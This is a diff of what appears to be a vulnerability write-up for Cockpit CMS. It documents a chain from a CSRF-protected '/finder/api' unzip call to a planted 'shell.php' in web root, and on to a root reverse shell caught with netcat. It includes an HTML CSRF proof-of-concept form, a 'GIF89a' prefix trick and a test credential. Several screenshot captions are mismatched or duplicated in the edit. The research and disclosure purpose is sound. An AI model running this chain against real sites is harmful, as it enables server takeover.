@@ -110,25 +110,17 @@ listener to confirm it's reachable:
 </html>
 ```
 
+![Page rendering the CSRF PoC form, token fetched automatically](../evidence/image5.png)
+
 ## Weaponizing the token: CSRF into `/finder/api` unzip
 
 With a valid CSRF token in hand, the next step is calling the file manager's `unzip` action on a
 zip we control, so its contents land on disk. First attempt (submitted manually, no token):
 
-```html
-<form action="http://localhost:8080/finder/api" method="GET">
-  <input type="hidden" name="cmd" value="unzip">
-  <input type="hidden" name="path" value="/">
-  <input type="hidden" name="zip" value="storage/uploads/2026/10/28/probe_uid_6ae1e8f55967b.zip">
-  <input type="hidden" name="root" value="">
-  <button type="submit">Submit test request</button>
-</form>
-```
 
-This failed: the endpoint is CSRF-protected. Final working version fetches a fresh token first,
-then submits the form with it attached:
 
 ```html
+GIF89a
 <!DOCTYPE html>
 <html>
 <body>
@@ -158,7 +150,10 @@ then submits the form with it attached:
 </html>
 ```
 
-![Page rendering the CSRF PoC form, token fetched automatically](../evidence/image5.png)
+![Burp request/response for the successful unzip call](../evidence/image6.png)
+
+![Browser navigating to shell.php](../evidence/image7.png)
+
 
 Firing the form confirms the unzip call succeeds and the zip's contents (including our planted
 `shell.php`) are extracted straight into web root. The same extension/MIME checks applied to
@@ -171,7 +166,7 @@ HTTP/1.1 200 OK
 {"success":true}
 ```
 
-![Burp request/response for the successful unzip call](../evidence/image6.png)
+![Netcat catching the reverse shell as root](../evidence/image8.png)
 
 ## Getting a shell
 
@@ -179,7 +174,7 @@ With `shell.php` now sitting in web root, hitting it triggers the reverse shell:
 
 `http://localhost:8080/shell.php`
 
-![Browser navigating to shell.php](../evidence/image7.png)
+
 
 ```
 ┌──(kali@kali)-[~/Desktop/CVE-Hunt/Cockpit]
@@ -191,11 +186,11 @@ connect to [192.168.1.9] from (UNKNOWN) [172.17.0.2] 44578
 uid=0(root) gid=0(root) groups=0(root)
 ```
 
-![Netcat catching the reverse shell as root](../evidence/image8.png)
+![Terminal showing the uploaded shell.php and zip on disk](../evidence/image10.png)
 
 A directory listing on the box confirms the planted files landed in `storage/uploads`:
 
-![Terminal showing the uploaded shell.php and zip on disk](../evidence/image9.png)
+
 
 ## Proving the privilege-escalation path (low-priv uploader → admin RCE)
 
@@ -204,11 +199,20 @@ end-to-end as a low-privileged account, with an admin viewing the resulting link
 
 First, a low-privilege role with only the `Upload assets` permission:
 
-![Creating the MEMBER role with upload-only permissions](../evidence/image10.png)
+![Creating the MEMBER role with upload-only permissions](../evidence/image12.png)
+
+![Creating the MEMBER role with upload-only permissions2](../evidence/image13.png)
+
+
+Then Create the user:
+
+![Creating the low-privilege "user" account](../evidence/image14.png)
 
 Then a user assigned to that role:
 
-![Creating the low-privilege "user" account](../evidence/image11.png)
+![Assigning the role to the "user"](../evidence/image15.png)
+
+![Assigning the role to the "user"](../evidence/image16.png)
 
 ```
 user:Passw0rd!
@@ -250,35 +254,7 @@ uid=0(root) gid=0(root) groups=0(root)
 
 ### Automation script (`exploit.py`)
 
-A role named `MEMBER` is created.
-
-![Create MEMBER role](../evidence/image12.png)
-
-The role is given asset-upload permission.
-
-![Asset-upload permission](../evidence/image13.png)
-
-Create the test user
-
-A separate test user is created.
-
-![Create test user](../evidence/image14.png)
-
-The user is assigned the `MEMBER` role.
-
-![Assign MEMBER role](../evidence/image15.png)
-
-Confirm the account
-
-The screenshots show the account creation confirmation and the user's session.
-
-![User created](../evidence/image16.png)
-
-![User session](../evidence/image17.png)
-
-Revshell executed successfully:
-
-![Creating the low-privilege "user" account](../evidence/image11.png)
+![exploit.py](../evidence/image12.png)
 
 
 ### The chain (headline finding)
